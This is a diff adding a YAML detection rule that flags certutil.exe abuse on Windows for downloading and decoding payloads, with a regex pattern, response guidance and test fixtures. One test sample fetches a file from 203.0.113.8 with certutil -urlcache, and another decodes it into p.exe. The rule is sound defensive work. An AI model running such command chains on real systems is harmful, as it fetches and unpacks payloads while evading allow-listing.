@@ -1,0 +1,42 @@
+id: windows-lolbin-certutil
+name: Certutil used to download or decode files
+description: >-
+  certutil.exe was run with -urlcache/-verifyctl (download) or
+  -decode/-decodehex (Base64 decoding). Attackers abuse this signed Windows
+  binary to fetch and unpack payloads.
+severity: high
+category: defense_evasion
+os: windows
+mitre: [T1105, T1140, T1218]
+tags: [lolbin]
+confidence: 0.8
+title: "certutil abuse on {{host}}"
+summary: "{{process.user}}: {{process.cmdline}} (parent {{process.parent_name}})"
+potential_impact: >-
+  Malware is downloaded or unpacked using a trusted, signed system binary,
+  evading application allow-listing.
+recommended_response: >-
+  Retrieve the URL and output file from the command line, analyse the file,
+  and block the URL. Review the parent process to find how the command was
+  started.
+false_positives:
+  - Rare administrative use of certutil -urlcache to inspect or clear the CryptoAPI cache.
+detect:
+  match:
+    category: process
+    action: process_start
+    process.name|basename: certutil.exe
+    process.cmdline|regex: '[-/](urlcache|verifyctl|decode|decodehex)\b'
+    not:
+      process.cmdline|regex: '[-/]urlcache\s+(\*\s+)?delete\b'
+tests:
+  - name: download and decode
+    expect: 2
+    events:
+      - {category: process, action: process_start, process: {name: certutil.exe, cmdline: "certutil.exe -urlcache -split -f http://203.0.113.8/p.txt C:\\Users\\Public\\p.txt"}}
+      - {category: process, action: process_start, process: {name: certutil.exe, cmdline: "certutil -decode C:\\Users\\Public\\p.txt C:\\Users\\Public\\p.exe"}}
+  - name: certificate administration
+    expect: 0
+    events:
+      - {category: process, action: process_start, process: {name: certutil.exe, cmdline: "certutil -store My"}}
+      - {category: process, action: process_start, process: {name: certutil.exe, cmdline: "certutil -urlcache * delete"}}
